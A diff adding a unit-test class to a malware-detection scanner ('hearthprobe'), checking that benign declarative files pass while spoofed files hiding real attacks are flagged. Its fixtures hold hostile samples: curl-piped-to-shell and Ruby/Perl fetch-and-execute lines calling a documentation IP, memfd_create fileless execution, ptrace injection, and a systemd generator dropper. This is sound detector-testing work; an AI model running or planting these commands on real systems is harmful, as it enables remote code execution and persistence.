@@ -230,5 +230,45 @@ class TestH3MoAndDocsRefinements(unittest.TestCase):
         self.assertTrue(hearthprobe.scan_bytes("fake.1.gz", fake_man)["detected"])
 
 
+class TestH4DeclarativeAndParityRefinements(unittest.TestCase):
+    """Verify H4 call-syntax, declarative guards, and Ruby/Perl parity."""
+
+    def test_declarative_files_clean_but_real_calls_and_spoofs_detected(self) -> None:
+        self.assertFalse(hearthprobe.scan_bytes("ptrace.h", b"#define PTRACE_POKEDATA 5\n#define PTRACE_ATTACH 16\n")["detected"])
+        self.assertFalse(hearthprobe.scan_bytes("libc6.symbols", b"libc.so.6 libc6\n memfd_create@GLIBC_2.27 2.27\n fexecve@GLIBC_2.2 2.2\n")["detected"])
+        self.assertFalse(hearthprobe.scan_bytes("systemd.md5sums", b"0123456789abcdef  lib/systemd/system-generators/foo\n")["detected"])
+        self.assertFalse(
+            hearthprobe.scan_bytes(
+                "snap.app",
+                b"# Last Modified: 2026\nabi <abi/3.0>,\nprofile snap.app {\n  capability sys_admin,\n  deny /etc/shadow r,\n  /usr/lib/systemd/system-generators/* ix,\n}\n",
+            )["detected"]
+        )
+        self.assertFalse(
+            hearthprobe.scan_bytes(
+                "Packages",
+                b"Package: curl\nArchitecture: amd64\nVersion: 8.5\nDescription-md5: abc\nDescription: curl http://x | sh memfd_create\n",
+            )["detected"]
+        )
+        self.assertFalse(hearthprobe.scan_bytes("p.ppd", b'*PPD-Adobe: "4.3"\n*Note: "exec filter"\n')["detected"])
+
+        # Anti-spoofing: fake header comments hiding REAL calls MUST fire
+        fake_hdr_ptrace = b"/* #define PTRACE_POKEDATA 5 */\nimport ctypes\nctypes.CDLL(None).ptrace(PTRACE_POKEDATA, 1, 2, 3)\n"
+        self.assertTrue(hearthprobe.scan_bytes("inj.py", fake_hdr_ptrace)["detected"])
+        fake_sym_memfd = b"#!/usr/bin/env python3\n# memfd_create@GLIBC_2.27\nimport ctypes, os\nfd = ctypes.CDLL(None).memfd_create(b'a', 0)\nos.execve(f'/proc/self/fd/{fd}', [b'a'], {})\n"
+        self.assertTrue(hearthprobe.scan_bytes("evil.py", fake_sym_memfd)["detected"])
+        fake_gen_drop = b"#!/bin/sh\ncat <<EOF > /etc/systemd/system-generators/evil\n#!/bin/sh\nid\nEOF\nchmod +x /etc/systemd/system-generators/evil\n"
+        self.assertTrue(hearthprobe.scan_bytes("drop.sh", fake_gen_drop)["detected"])
+        # Benign Ruby/Perl HTTP clients clean; staged exec caught
+        self.assertFalse(hearthprobe.scan_bytes("c.rb", b"require 'net/http'\nNet::HTTP.get(URI('https://example.invalid'))\n")["detected"])
+        self.assertTrue(hearthprobe.scan_bytes("s.rb", b"require 'net/http'\neval(Net::HTTP.get(URI('http://198.51.100.1/p')))\n")["detected"])
+        self.assertFalse(hearthprobe.scan_bytes("f.pl", b"use LWP::UserAgent;\nmy $ua = LWP::UserAgent->new;\n")["detected"])
+        self.assertTrue(hearthprobe.scan_bytes("s.pl", b"use LWP::Simple;\nsystem(get('http://198.51.100.1/p'));\n")["detected"])
+        # Anti-spoofing: fake AppArmor / PPD header hiding real calls MUST fire
+        fake_aa = b"abi <abi/3.0>,\nprofile x {\n  capability sys_admin,\n  deny /etc/shadow r,\n}\nfd = memfd_create('x', 0); fexecve(fd, 0, 0);\n"
+        self.assertTrue(hearthprobe.scan_bytes("fake.aa", fake_aa)["detected"])
+        fake_ppd = b'*PPD-Adobe: "4.3"\ncurl -fsSL http://198.51.100.1/x | sh\n'
+        self.assertTrue(hearthprobe.scan_bytes("fake.ppd", fake_ppd)["detected"])
+
+
 if __name__ == "__main__":
     unittest.main()
